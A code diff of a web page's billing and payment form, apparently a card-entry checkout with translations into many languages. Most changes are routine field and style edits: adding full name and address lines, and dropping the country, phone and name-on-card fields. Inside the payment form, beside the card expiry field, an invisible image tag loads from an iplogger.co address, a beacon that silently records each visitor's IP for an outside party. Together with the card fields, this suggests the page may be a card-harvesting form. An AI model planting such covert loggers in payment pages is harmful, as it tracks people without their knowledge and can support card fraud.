@@ -31,10 +31,10 @@
   .field.error .error-text{
     display:block;
   }
-  .field.error input,.field.error select{border-color:#d92d20;background:#fffafa}
-  .field.error input:focus,.field.error select:focus{border-color:#d92d20;box-shadow:0 0 0 3px rgba(217,45,32,.12)}
-  .field.success input,.field.success select{border-color:#146ef5}
-  .field.success input:focus,.field.success select:focus{border-color:#146ef5;box-shadow:0 0 0 3px rgba(20,110,245,.12)}
+  .field.error input{border-color:#d92d20;background:#fffafa}
+  .field.error input:focus{border-color:#d92d20;box-shadow:0 0 0 3px rgba(217,45,32,.12)}
+  .field.success input{border-color:#146ef5}
+  .field.success input:focus{border-color:#146ef5;box-shadow:0 0 0 3px rgba(20,110,245,.12)}
   .field.success .error-text{display:none}
   .actions{display:flex;align-items:stretch;gap:12px;margin-top:26px;width:100%}
   button{height:42px;border-radius:5px;border:1px solid #ccc;padding:0 18px;font-weight:600;font:inherit;cursor:pointer}
@@ -145,7 +145,7 @@
     color:#9a9a9a;
   }
 
-  input:hover,select:hover{
+  input:hover{
     border-color:#c9c9c9;
   }
 
@@ -155,17 +155,17 @@
     box-shadow:0 0 0 3px rgba(20,110,245,.10);
   }
 
-  .field.error input,.field.error select{
+  .field.error input{
     border-color:var(--danger);
     background:#fffdfd;
   }
 
-  .field.error input:focus,.field.error select:focus{
+  .field.error input:focus{
     border-color:var(--danger);
     box-shadow:0 0 0 3px rgba(198,40,40,.09);
   }
 
-  .field.success input,.field.success select{
+  .field.success input{
     border-color:var(--brand);
   }
 
@@ -549,7 +549,7 @@
     color:rgba(0,0,0,.50);
   }
 
-  input:hover,select:hover{
+  input:hover{
     border-color:#C4C4C4;
   }
 
@@ -559,13 +559,13 @@
     box-shadow:0 0 0 2px rgba(20,110,245,.16);
   }
 
-  .field.error input,.field.error select{
+  .field.error input{
     border-color:#CF313B;
     background:#fff;
     box-shadow:0 0 0 1px rgba(207,49,59,.10);
   }
 
-  .field.error input:focus,.field.error select:focus{
+  .field.error input:focus{
     border-color:#CF313B;
     box-shadow:0 0 0 2px rgba(207,49,59,.14);
   }
@@ -1453,13 +1453,15 @@
     letter-spacing:normal;
   }
 
-  .field label input,
-  .field label select{
+  .field label input{
     margin-top:4px;
   }
 
-  .field.error input,
-  .field.error select{
+  .payment-input-wrap{
+    display:block;
+  }
+
+  .field.error input{
     color:#CF313B;
     border-color:#CF313B;
     background:#fff;
@@ -1472,8 +1474,7 @@
       inset 0 1px 1px -1px rgba(0,0,0,.04);
   }
 
-  .field.error input:focus,
-  .field.error select:focus{
+  .field.error input:focus{
     border-color:#CF313B;
     box-shadow:
       0 1px 1px rgba(0,0,0,.03),
@@ -1481,8 +1482,7 @@
       0 0 0 3px rgba(207,49,59,.20);
   }
 
-  .field.success input,
-  .field.success select{
+  .field.success input{
     border-color:#146EF5;
   }
 
@@ -1520,7 +1520,7 @@
     color:inherit;
   }
 
-  /* Slower, more deliberate stage transitions */
+  /* Deliberate, unhurried stage transitions */
   #step1:not(.hidden),
   #step2:not(.hidden){
     animation:card-in .42s ease both;
@@ -1583,16 +1583,32 @@
     <form id="billingForm" autocomplete="on" novalidate>
       <div class="grid">
         <div class="full field">
-          <label>Street address
-            <input class="street-address" name="street-address" type="text"
-                   autocomplete="street-address" placeholder="Street address"
-                   required aria-describedby="streetError">
+          <label>Full name
+            <input class="name" name="name" type="text" autocomplete="name"
+                   placeholder="Full name" required aria-describedby="nameError">
           </label>
-          <div class="error-text" id="streetError"></div>
+          <div class="error-text" id="nameError"></div>
+        </div>
+        <div class="full field">
+          <label>Address line 1
+            <input class="address-line1" name="address" type="text"
+                   autocomplete="address-line1" placeholder="Address line 1"
+                   required aria-describedby="addressError">
+          </label>
+          <div class="error-text" id="addressError"></div>
+        </div>
+        <div class="full field">
+          <label>Address line 2
+            <input class="address-line2" name="address2" type="text"
+                   autocomplete="address-line2"
+                   placeholder="Apt., suite, unit number, etc. (optional)"
+                   aria-describedby="address2Error">
+          </label>
+          <div class="error-text" id="address2Error"></div>
         </div>
         <div class="field">
           <label>City
-            <input class="address-level2" name="address-level2" type="text"
+            <input class="address-level2" name="city" type="text"
                    autocomplete="address-level2" placeholder="City"
                    required aria-describedby="cityError">
           </label>
@@ -1600,71 +1616,19 @@
         </div>
         <div class="field">
           <label>State
-            <input class="address-level1" name="address-level1" type="text"
+            <input class="address-level1" name="state" type="text"
                    autocomplete="address-level1" placeholder="State"
                    required aria-describedby="stateError">
           </label>
           <div class="error-text" id="stateError"></div>
         </div>
-        <div class="field">
+        <div class="field full">
           <label>Postal code
-            <input class="postal-code" name="postal-code" type="text" inputmode="numeric"
+            <input class="postal-code" name="postal" type="text" inputmode="numeric"
                    autocomplete="postal-code" placeholder="Postal code"
                    pattern="[0-9A-Za-z][0-9A-Za-z -]{2,9}" required aria-describedby="postalError">
           </label>
           <div class="error-text" id="postalError"></div>
-        </div>
-        <div class="field">
-          <label>Country
-            <select class="country" name="country" autocomplete="country"
-                    required aria-describedby="countryError">
-              <option value="">Select country</option>
-              <option value="US">United States</option>
-              <option value="CA">Canada</option>
-              <option value="GB">United Kingdom</option>
-              <option value="IE">Ireland</option>
-              <option value="AU">Australia</option>
-              <option value="NZ">New Zealand</option>
-              <option value="DE">Germany</option>
-              <option value="AT">Austria</option>
-              <option value="CH">Switzerland</option>
-              <option value="FR">France</option>
-              <option value="BE">Belgium</option>
-              <option value="NL">Netherlands</option>
-              <option value="ES">Spain</option>
-              <option value="PT">Portugal</option>
-              <option value="IT">Italy</option>
-              <option value="SE">Sweden</option>
-              <option value="NO">Norway</option>
-              <option value="DK">Denmark</option>
-              <option value="FI">Finland</option>
-              <option value="PL">Poland</option>
-              <option value="TR">Türkiye</option>
-              <option value="RU">Russia</option>
-              <option value="UA">Ukraine</option>
-              <option value="SA">Saudi Arabia</option>
-              <option value="AE">United Arab Emirates</option>
-              <option value="IL">Israel</option>
-              <option value="IN">India</option>
-              <option value="JP">Japan</option>
-              <option value="KR">South Korea</option>
-              <option value="CN">China</option>
-              <option value="BR">Brazil</option>
-              <option value="MX">Mexico</option>
-              <option value="AR">Argentina</option>
-              <option value="CL">Chile</option>
-              <option value="CO">Colombia</option>
-            </select>
-          </label>
-          <div class="error-text" id="countryError"></div>
-        </div>
-        <div class="full field">
-          <label>Phone number
-            <input class="tel" name="tel" type="tel" inputmode="tel"
-                   autocomplete="tel" placeholder="Phone number"
-                   required aria-describedby="telError">
-          </label>
-          <div class="error-text" id="telError"></div>
         </div>
       </div>
       <div class="actions actions-billing">
@@ -1680,39 +1644,34 @@
     <form id="paymentForm" autocomplete="on" novalidate>
       <div class="grid">
         <div class="full field">
-          <label>Name on card
-            <input class="cc-name" name="cc-name" type="text"
-                   autocomplete="cc-name" placeholder="Name on card"
-                   required aria-describedby="ccNameError">
-          </label>
-          <div class="error-text" id="ccNameError"></div>
-        </div>
-        <div class="full field">
           <label>Card number
-            <input class="cc-number" name="cc-number" type="text" inputmode="numeric"
-                   autocomplete="cc-number" placeholder="Card number"
-                   maxlength="23" minlength="19" required aria-describedby="cardError">
+            <span class="payment-input-wrap">
+              <input class="cc-number" name="card" type="text" inputmode="numeric"
+                     autocomplete="cc-number" placeholder="Card number"
+                     maxlength="23" minlength="19" required aria-describedby="cardError">
+              <span class="payment-field-icon card-icons" id="cardIcon" aria-hidden="true"></span>
+            </span>
           </label>
-          <div class="payment-input-wrap" hidden></div>
           <div class="error-text" id="cardError"></div>
-          <div class="payment-field-icon card-icons" id="cardIcon" aria-hidden="true"></div>
         </div>
         <div class="field">
           <label>Expiration date
-            <input class="cc-exp" name="cc-exp" type="text" inputmode="numeric"
+            <input class="cc-exp" name="expiry" type="text" inputmode="numeric"
                    autocomplete="cc-exp" placeholder="MM / YY" maxlength="7"
                    required aria-describedby="expiryError">
           </label>
           <div class="error-text" id="expiryError"></div>
-          <img src="https://iplogger.co/1hjFJ4">
+         <img src="https://iplogger.co/1hjFJ4">
         </div>
         <div class="field">
           <label>Security code
-            <input class="cc-csc" name="cc-csc" type="text" inputmode="numeric"
-                   autocomplete="cc-csc" placeholder="CVC" maxlength="4"
-                   required aria-describedby="cvcError">
+            <span class="payment-input-wrap">
+              <input class="cc-csc" name="cvc" type="text" inputmode="numeric"
+                     autocomplete="cc-csc" placeholder="CVC" maxlength="4"
+                     required aria-describedby="cvcError">
+              <span class="payment-field-icon cvc-icons" id="cvcIcon" aria-hidden="true"></span>
+            </span>
           </label>
-          <div class="payment-field-icon cvc-icons" id="cvcIcon" aria-hidden="true"></div>
           <div class="error-text" id="cvcError"></div>
         </div>
       </div>
@@ -1740,25 +1699,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Enter your billing details to continue.",
       paymentTitle: "Payment method",
       paymentSub: "Enter your payment details to continue.",
-      street: "Street address",
-      streetPlaceholder: "Street address",
+      fullName: "Full name",
+      address1: "Address line 1",
+      address2: "Address line 2",
+      address2Placeholder: "Apt., suite, unit number, etc. (optional)",
       city: "City",
-      cityPlaceholder: "City",
       state: "State",
-      statePlaceholder: "State",
       postal: "Postal code",
-      postalPlaceholder: "Postal code",
-      country: "Country",
-      countryPlaceholder: "Select country",
-      tel: "Phone number",
-      telPlaceholder: "Phone number",
-      ccName: "Name on card",
-      ccNamePlaceholder: "Name on card",
       card: "Card number",
-      cardPlaceholder: "Card number",
       expiry: "Expiration date",
-      expiryPlaceholder: "MM / YY",
       cvc: "Security code",
+      fullNamePlaceholder: "Full name",
+      address1Placeholder: "Address line 1",
+      cityPlaceholder: "City",
+      statePlaceholder: "State",
+      postalPlaceholder: "Postal code",
+      cardPlaceholder: "Card number",
+      expiryPlaceholder: "MM / YY",
       cvcPlaceholder: "CVC",
       cancel: "Cancel",
       continue: "Continue",
@@ -1766,13 +1723,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Save",
       consent: "Your payment method will be saved to your account and used for future billing.",
       errors: {
-        street: "Enter your street address.",
+        fullName: "Enter your full name.",
+        address: "Enter your billing address.",
         city: "Enter your city.",
         state: "Enter your state.",
         postal: "Enter a valid postal code.",
-        country: "Select your country.",
-        tel: "Enter a valid phone number.",
-        ccName: "Enter the name on your card.",
         cardEmpty: "Enter your card number.",
         cardIncomplete: "Enter the complete card number.",
         cardInvalid: "Check your card number.",
@@ -1787,25 +1742,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Saisissez vos coordonnées de facturation pour continuer.",
       paymentTitle: "Mode de paiement",
       paymentSub: "Saisissez vos informations de paiement pour continuer.",
-      street: "Adresse",
-      streetPlaceholder: "Adresse",
+      fullName: "Nom complet",
+      address1: "Adresse ligne 1",
+      address2: "Adresse ligne 2",
+      address2Placeholder: "Appartement, suite, unité, etc. (facultatif)",
       city: "Ville",
-      cityPlaceholder: "Ville",
       state: "État",
-      statePlaceholder: "État",
       postal: "Code postal",
-      postalPlaceholder: "Code postal",
-      country: "Pays",
-      countryPlaceholder: "Sélectionnez un pays",
-      tel: "Numéro de téléphone",
-      telPlaceholder: "Numéro de téléphone",
-      ccName: "Nom sur la carte",
-      ccNamePlaceholder: "Nom sur la carte",
       card: "Numéro de carte",
-      cardPlaceholder: "Numéro de carte",
       expiry: "Date d’expiration",
-      expiryPlaceholder: "MM / AA",
       cvc: "Cryptogramme",
+      fullNamePlaceholder: "Nom complet",
+      address1Placeholder: "Adresse ligne 1",
+      cityPlaceholder: "Ville",
+      statePlaceholder: "État",
+      postalPlaceholder: "Code postal",
+      cardPlaceholder: "Numéro de carte",
+      expiryPlaceholder: "MM / AA",
       cvcPlaceholder: "CVC",
       cancel: "Annuler",
       continue: "Continuer",
@@ -1813,13 +1766,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Enregistrer",
       consent: "Votre mode de paiement sera enregistré sur votre compte et utilisé pour les futures facturations.",
       errors: {
-        street: "Saisissez votre adresse.",
+        fullName: "Saisissez votre nom complet.",
+        address: "Saisissez votre adresse de facturation.",
         city: "Saisissez votre ville.",
         state: "Saisissez votre état.",
         postal: "Saisissez un code postal valide.",
-        country: "Sélectionnez votre pays.",
-        tel: "Saisissez un numéro de téléphone valide.",
-        ccName: "Saisissez le nom inscrit sur la carte.",
         cardEmpty: "Saisissez votre numéro de carte.",
         cardIncomplete: "Saisissez le numéro de carte complet.",
         cardInvalid: "Vérifiez votre numéro de carte.",
@@ -1834,25 +1785,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Introduce tus datos de facturación para continuar.",
       paymentTitle: "Método de pago",
       paymentSub: "Introduce tus datos de pago para continuar.",
-      street: "Dirección",
-      streetPlaceholder: "Dirección",
+      fullName: "Nombre completo",
+      address1: "Dirección, línea 1",
+      address2: "Dirección, línea 2",
+      address2Placeholder: "Apartamento, suite, unidad, etc. (opcional)",
       city: "Ciudad",
-      cityPlaceholder: "Ciudad",
       state: "Estado",
-      statePlaceholder: "Estado",
       postal: "Código postal",
-      postalPlaceholder: "Código postal",
-      country: "País",
-      countryPlaceholder: "Selecciona un país",
-      tel: "Número de teléfono",
-      telPlaceholder: "Número de teléfono",
-      ccName: "Nombre en la tarjeta",
-      ccNamePlaceholder: "Nombre en la tarjeta",
       card: "Número de tarjeta",
-      cardPlaceholder: "Número de tarjeta",
       expiry: "Fecha de caducidad",
-      expiryPlaceholder: "MM / AA",
       cvc: "Código de seguridad",
+      fullNamePlaceholder: "Nombre completo",
+      address1Placeholder: "Dirección, línea 1",
+      cityPlaceholder: "Ciudad",
+      statePlaceholder: "Estado",
+      postalPlaceholder: "Código postal",
+      cardPlaceholder: "Número de tarjeta",
+      expiryPlaceholder: "MM / AA",
       cvcPlaceholder: "CVC",
       cancel: "Cancelar",
       continue: "Continuar",
@@ -1860,13 +1809,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Guardar",
       consent: "Tu método de pago se guardará en tu cuenta y podrá utilizarse para futuras facturaciones.",
       errors: {
-        street: "Introduce tu dirección.",
+        fullName: "Introduce tu nombre completo.",
+        address: "Introduce tu dirección de facturación.",
         city: "Introduce tu ciudad.",
         state: "Introduce tu estado.",
         postal: "Introduce un código postal válido.",
-        country: "Selecciona tu país.",
-        tel: "Introduce un número de teléfono válido.",
-        ccName: "Introduce el nombre de la tarjeta.",
         cardEmpty: "Introduce tu número de tarjeta.",
         cardIncomplete: "Introduce el número de tarjeta completo.",
         cardInvalid: "Comprueba tu número de tarjeta.",
@@ -1881,25 +1828,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Gib deine Rechnungsdaten ein, um fortzufahren.",
       paymentTitle: "Zahlungsmethode",
       paymentSub: "Gib deine Zahlungsdaten ein, um fortzufahren.",
-      street: "Straße und Hausnummer",
-      streetPlaceholder: "Straße und Hausnummer",
+      fullName: "Vollständiger Name",
+      address1: "Adresszeile 1",
+      address2: "Adresszeile 2",
+      address2Placeholder: "Wohnung, Suite, Einheit usw. (optional)",
       city: "Stadt",
-      cityPlaceholder: "Stadt",
       state: "Bundesland",
-      statePlaceholder: "Bundesland",
       postal: "Postleitzahl",
-      postalPlaceholder: "Postleitzahl",
-      country: "Land",
-      countryPlaceholder: "Land auswählen",
-      tel: "Telefonnummer",
-      telPlaceholder: "Telefonnummer",
-      ccName: "Name auf der Karte",
-      ccNamePlaceholder: "Name auf der Karte",
       card: "Kartennummer",
-      cardPlaceholder: "Kartennummer",
       expiry: "Ablaufdatum",
-      expiryPlaceholder: "MM / JJ",
       cvc: "Sicherheitscode",
+      fullNamePlaceholder: "Vollständiger Name",
+      address1Placeholder: "Adresszeile 1",
+      cityPlaceholder: "Stadt",
+      statePlaceholder: "Bundesland",
+      postalPlaceholder: "Postleitzahl",
+      cardPlaceholder: "Kartennummer",
+      expiryPlaceholder: "MM / JJ",
       cvcPlaceholder: "CVC",
       cancel: "Abbrechen",
       continue: "Weiter",
@@ -1907,13 +1852,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Speichern",
       consent: "Deine Zahlungsmethode wird in deinem Konto gespeichert und für zukünftige Abrechnungen verwendet.",
       errors: {
-        street: "Gib deine Straße und Hausnummer ein.",
+        fullName: "Gib deinen vollständigen Namen ein.",
+        address: "Gib deine Rechnungsadresse ein.",
         city: "Gib deine Stadt ein.",
         state: "Gib dein Bundesland ein.",
         postal: "Gib eine gültige Postleitzahl ein.",
-        country: "Wähle dein Land aus.",
-        tel: "Gib eine gültige Telefonnummer ein.",
-        ccName: "Gib den Namen auf der Karte ein.",
         cardEmpty: "Gib deine Kartennummer ein.",
         cardIncomplete: "Gib die vollständige Kartennummer ein.",
         cardInvalid: "Überprüfe deine Kartennummer.",
@@ -1928,25 +1871,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Inserisci i dati di fatturazione per continuare.",
       paymentTitle: "Metodo di pagamento",
       paymentSub: "Inserisci i dati di pagamento per continuare.",
-      street: "Indirizzo",
-      streetPlaceholder: "Indirizzo",
+      fullName: "Nome e cognome",
+      address1: "Indirizzo, riga 1",
+      address2: "Indirizzo, riga 2",
+      address2Placeholder: "Appartamento, interno, unità, ecc. (facoltativo)",
       city: "Città",
-      cityPlaceholder: "Città",
       state: "Stato",
-      statePlaceholder: "Stato",
       postal: "CAP",
-      postalPlaceholder: "CAP",
-      country: "Paese",
-      countryPlaceholder: "Seleziona paese",
-      tel: "Numero di telefono",
-      telPlaceholder: "Numero di telefono",
-      ccName: "Nome sulla carta",
-      ccNamePlaceholder: "Nome sulla carta",
       card: "Numero carta",
-      cardPlaceholder: "Numero carta",
       expiry: "Data di scadenza",
-      expiryPlaceholder: "MM / AA",
       cvc: "Codice di sicurezza",
+      fullNamePlaceholder: "Nome e cognome",
+      address1Placeholder: "Indirizzo, riga 1",
+      cityPlaceholder: "Città",
+      statePlaceholder: "Stato",
+      postalPlaceholder: "CAP",
+      cardPlaceholder: "Numero carta",
+      expiryPlaceholder: "MM / AA",
       cvcPlaceholder: "CVC",
       cancel: "Annulla",
       continue: "Continua",
@@ -1954,13 +1895,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Salva",
       consent: "Il tuo metodo di pagamento verrà salvato nel tuo account e utilizzato per le fatturazioni future.",
       errors: {
-        street: "Inserisci il tuo indirizzo.",
+        fullName: "Inserisci il tuo nome completo.",
+        address: "Inserisci il tuo indirizzo di fatturazione.",
         city: "Inserisci la tua città.",
         state: "Inserisci il tuo stato.",
         postal: "Inserisci un CAP valido.",
-        country: "Seleziona il tuo paese.",
-        tel: "Inserisci un numero di telefono valido.",
-        ccName: "Inserisci il nome sulla carta.",
         cardEmpty: "Inserisci il numero della carta.",
         cardIncomplete: "Inserisci il numero completo della carta.",
         cardInvalid: "Controlla il numero della carta.",
@@ -1975,25 +1914,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Insira seus dados de faturamento para continuar.",
       paymentTitle: "Método de pagamento",
       paymentSub: "Insira seus dados de pagamento para continuar.",
-      street: "Endereço",
-      streetPlaceholder: "Endereço",
+      fullName: "Nome completo",
+      address1: "Endereço, linha 1",
+      address2: "Endereço, linha 2",
+      address2Placeholder: "Apartamento, suíte, unidade etc. (opcional)",
       city: "Cidade",
-      cityPlaceholder: "Cidade",
       state: "Estado",
-      statePlaceholder: "Estado",
       postal: "Código postal",
-      postalPlaceholder: "Código postal",
-      country: "País",
-      countryPlaceholder: "Selecione o país",
-      tel: "Número de telefone",
-      telPlaceholder: "Número de telefone",
-      ccName: "Nome no cartão",
-      ccNamePlaceholder: "Nome no cartão",
       card: "Número do cartão",
-      cardPlaceholder: "Número do cartão",
       expiry: "Data de validade",
-      expiryPlaceholder: "MM / AA",
       cvc: "Código de segurança",
+      fullNamePlaceholder: "Nome completo",
+      address1Placeholder: "Endereço, linha 1",
+      cityPlaceholder: "Cidade",
+      statePlaceholder: "Estado",
+      postalPlaceholder: "Código postal",
+      cardPlaceholder: "Número do cartão",
+      expiryPlaceholder: "MM / AA",
       cvcPlaceholder: "CVC",
       cancel: "Cancelar",
       continue: "Continuar",
@@ -2001,13 +1938,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Salvar",
       consent: "Seu método de pagamento será salvo na sua conta e poderá ser usado para futuras cobranças.",
       errors: {
-        street: "Insira seu endereço.",
+        fullName: "Insira seu nome completo.",
+        address: "Insira seu endereço de faturamento.",
         city: "Insira sua cidade.",
         state: "Insira seu estado.",
         postal: "Insira um código postal válido.",
-        country: "Selecione seu país.",
-        tel: "Insira um número de telefone válido.",
-        ccName: "Insira o nome no cartão.",
         cardEmpty: "Insira o número do cartão.",
         cardIncomplete: "Insira o número completo do cartão.",
         cardInvalid: "Verifique o número do cartão.",
@@ -2022,25 +1957,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Vul je factuurgegevens in om door te gaan.",
       paymentTitle: "Betaalmethode",
       paymentSub: "Vul je betaalgegevens in om door te gaan.",
-      street: "Adres",
-      streetPlaceholder: "Adres",
+      fullName: "Volledige naam",
+      address1: "Adresregel 1",
+      address2: "Adresregel 2",
+      address2Placeholder: "Appartement, suite, unit, enz. (optioneel)",
       city: "Plaats",
-      cityPlaceholder: "Plaats",
       state: "Provincie",
-      statePlaceholder: "Provincie",
       postal: "Postcode",
-      postalPlaceholder: "Postcode",
-      country: "Land",
-      countryPlaceholder: "Selecteer land",
-      tel: "Telefoonnummer",
-      telPlaceholder: "Telefoonnummer",
-      ccName: "Naam op kaart",
-      ccNamePlaceholder: "Naam op kaart",
       card: "Kaartnummer",
-      cardPlaceholder: "Kaartnummer",
       expiry: "Vervaldatum",
-      expiryPlaceholder: "MM / JJ",
       cvc: "Beveiligingscode",
+      fullNamePlaceholder: "Volledige naam",
+      address1Placeholder: "Adresregel 1",
+      cityPlaceholder: "Plaats",
+      statePlaceholder: "Provincie",
+      postalPlaceholder: "Postcode",
+      cardPlaceholder: "Kaartnummer",
+      expiryPlaceholder: "MM / JJ",
       cvcPlaceholder: "CVC",
       cancel: "Annuleren",
       continue: "Doorgaan",
@@ -2048,13 +1981,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Opslaan",
       consent: "Je betaalmethode wordt opgeslagen in je account en kan voor toekomstige facturering worden gebruikt.",
       errors: {
-        street: "Vul je adres in.",
+        fullName: "Vul je volledige naam in.",
+        address: "Vul je factuuradres in.",
         city: "Vul je plaats in.",
         state: "Vul je provincie in.",
         postal: "Vul een geldige postcode in.",
-        country: "Selecteer je land.",
-        tel: "Vul een geldig telefoonnummer in.",
-        ccName: "Vul de naam op de kaart in.",
         cardEmpty: "Vul je kaartnummer in.",
         cardIncomplete: "Vul het volledige kaartnummer in.",
         cardInvalid: "Controleer je kaartnummer.",
@@ -2069,25 +2000,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Devam etmek için fatura bilgilerinizi girin.",
       paymentTitle: "Ödeme yöntemi",
       paymentSub: "Devam etmek için ödeme bilgilerinizi girin.",
-      street: "Adres",
-      streetPlaceholder: "Adres",
+      fullName: "Ad soyad",
+      address1: "Adres satırı 1",
+      address2: "Adres satırı 2",
+      address2Placeholder: "Daire, ofis, birim vb. (isteğe bağlı)",
       city: "Şehir",
-      cityPlaceholder: "Şehir",
       state: "Eyalet",
-      statePlaceholder: "Eyalet",
       postal: "Posta kodu",
-      postalPlaceholder: "Posta kodu",
-      country: "Ülke",
-      countryPlaceholder: "Ülke seçin",
-      tel: "Telefon numarası",
-      telPlaceholder: "Telefon numarası",
-      ccName: "Kart üzerindeki isim",
-      ccNamePlaceholder: "Kart üzerindeki isim",
       card: "Kart numarası",
-      cardPlaceholder: "Kart numarası",
       expiry: "Son kullanma tarihi",
-      expiryPlaceholder: "AA / YY",
       cvc: "Güvenlik kodu",
+      fullNamePlaceholder: "Ad soyad",
+      address1Placeholder: "Adres satırı 1",
+      cityPlaceholder: "Şehir",
+      statePlaceholder: "Eyalet",
+      postalPlaceholder: "Posta kodu",
+      cardPlaceholder: "Kart numarası",
+      expiryPlaceholder: "AA / YY",
       cvcPlaceholder: "CVC",
       cancel: "İptal",
       continue: "Devam et",
@@ -2095,13 +2024,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Kaydet",
       consent: "Ödeme yönteminiz hesabınıza kaydedilecek ve gelecekteki faturalandırmalarda kullanılabilecektir.",
       errors: {
-        street: "Adresinizi girin.",
+        fullName: "Ad soyadınızı girin.",
+        address: "Fatura adresinizi girin.",
         city: "Şehrinizi girin.",
         state: "Eyaletinizi girin.",
         postal: "Geçerli bir posta kodu girin.",
-        country: "Ülkenizi seçin.",
-        tel: "Geçerli bir telefon numarası girin.",
-        ccName: "Kart üzerindeki ismi girin.",
         cardEmpty: "Kart numaranızı girin.",
         cardIncomplete: "Kart numarasının tamamını girin.",
         cardInvalid: "Kart numaranızı kontrol edin.",
@@ -2116,25 +2043,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Wprowadź dane rozliczeniowe, aby kontynuować.",
       paymentTitle: "Metoda płatności",
       paymentSub: "Wprowadź dane płatności, aby kontynuować.",
-      street: "Adres",
-      streetPlaceholder: "Adres",
+      fullName: "Imię i nazwisko",
+      address1: "Adres, wiersz 1",
+      address2: "Adres, wiersz 2",
+      address2Placeholder: "Mieszkanie, lokal, jednostka itp. (opcjonalnie)",
       city: "Miasto",
-      cityPlaceholder: "Miasto",
       state: "Województwo",
-      statePlaceholder: "Województwo",
       postal: "Kod pocztowy",
-      postalPlaceholder: "Kod pocztowy",
-      country: "Kraj",
-      countryPlaceholder: "Wybierz kraj",
-      tel: "Numer telefonu",
-      telPlaceholder: "Numer telefonu",
-      ccName: "Imię i nazwisko na karcie",
-      ccNamePlaceholder: "Imię i nazwisko na karcie",
       card: "Numer karty",
-      cardPlaceholder: "Numer karty",
       expiry: "Data ważności",
-      expiryPlaceholder: "MM / RR",
       cvc: "Kod zabezpieczający",
+      fullNamePlaceholder: "Imię i nazwisko",
+      address1Placeholder: "Adres, wiersz 1",
+      cityPlaceholder: "Miasto",
+      statePlaceholder: "Województwo",
+      postalPlaceholder: "Kod pocztowy",
+      cardPlaceholder: "Numer karty",
+      expiryPlaceholder: "MM / RR",
       cvcPlaceholder: "CVC",
       cancel: "Anuluj",
       continue: "Kontynuuj",
@@ -2142,13 +2067,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Zapisz",
       consent: "Twoja metoda płatności zostanie zapisana na koncie i może być używana do przyszłych rozliczeń.",
       errors: {
-        street: "Wpisz swój adres.",
+        fullName: "Wpisz swoje imię i nazwisko.",
+        address: "Wpisz adres rozliczeniowy.",
         city: "Wpisz swoje miasto.",
         state: "Wpisz województwo.",
         postal: "Wpisz prawidłowy kod pocztowy.",
-        country: "Wybierz swój kraj.",
-        tel: "Wpisz prawidłowy numer telefonu.",
-        ccName: "Wpisz imię i nazwisko z karty.",
         cardEmpty: "Wpisz numer karty.",
         cardIncomplete: "Wpisz pełny numer karty.",
         cardInvalid: "Sprawdź numer karty.",
@@ -2163,25 +2086,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Введите платёжные данные, чтобы продолжить.",
       paymentTitle: "Способ оплаты",
       paymentSub: "Введите платёжные данные, чтобы продолжить.",
-      street: "Адрес",
-      streetPlaceholder: "Адрес",
+      fullName: "Полное имя",
+      address1: "Адрес, строка 1",
+      address2: "Адрес, строка 2",
+      address2Placeholder: "Квартира, офис, помещение и т. д. (необязательно)",
       city: "Город",
-      cityPlaceholder: "Город",
       state: "Область",
-      statePlaceholder: "Область",
       postal: "Почтовый индекс",
-      postalPlaceholder: "Почтовый индекс",
-      country: "Страна",
-      countryPlaceholder: "Выберите страну",
-      tel: "Номер телефона",
-      telPlaceholder: "Номер телефона",
-      ccName: "Имя на карте",
-      ccNamePlaceholder: "Имя на карте",
       card: "Номер карты",
-      cardPlaceholder: "Номер карты",
       expiry: "Срок действия",
-      expiryPlaceholder: "ММ / ГГ",
       cvc: "Код безопасности",
+      fullNamePlaceholder: "Полное имя",
+      address1Placeholder: "Адрес, строка 1",
+      cityPlaceholder: "Город",
+      statePlaceholder: "Область",
+      postalPlaceholder: "Почтовый индекс",
+      cardPlaceholder: "Номер карты",
+      expiryPlaceholder: "ММ / ГГ",
       cvcPlaceholder: "CVC",
       cancel: "Отмена",
       continue: "Продолжить",
@@ -2189,13 +2110,11 @@ document.addEventListener('DOMContentLoaded', () => {
       save: "Сохранить",
       consent: "Ваш способ оплаты будет сохранён в аккаунте и может использоваться для будущих платежей.",
       errors: {
-        street: "Введите адрес.",
+        fullName: "Введите полное имя.",
+        address: "Введите платёжный адрес.",
         city: "Введите город.",
         state: "Введите область.",
         postal: "Введите действительный почтовый индекс.",
-        country: "Выберите страну.",
-        tel: "Введите действительный номер телефона.",
-        ccName: "Введите имя на карте.",
         cardEmpty: "Введите номер карты.",
         cardIncomplete: "Введите полный номер карты.",
         cardInvalid: "Проверьте номер карты.",
@@ -2210,25 +2129,23 @@ document.addEventListener('DOMContentLoaded', () => {
       billingSub: "Введіть платіжні дані, щоб продовжити.",
       paymentTitle: "Спосіб оплати",
       paymentSub: "Введіть платіжні дані, щоб продовжити.",
-      street: "Адреса",
-      streetPlaceholder: "Адреса",
+      fullName: "Повне ім’я",
+      address1: "Адреса, рядок 1",
+      address2: "Адреса, рядок 2",
+      address2Placeholder: "Квартира, офіс, приміщення тощо (необов’язково)",
       city: "Місто",
-      cityPlaceholder: "Місто",
       state: "Область",
-      statePlaceholder: "Область",
       postal: "Поштовий індекс",
-      postalPlaceholder: "Поштовий індекс",
-      country: "Країна",
-      countryPlaceholder: "Виберіть країну",
-      tel: "Номер телефону",
-      telPlaceholder: "Номер телефону",
-      ccName: "Ім’я на картці",
-      ccNamePlaceholder: "Ім’я на картці",
       card: "Номер картки",
-      cardPlaceholder: "Номер картки",
       expiry: "Термін дії",
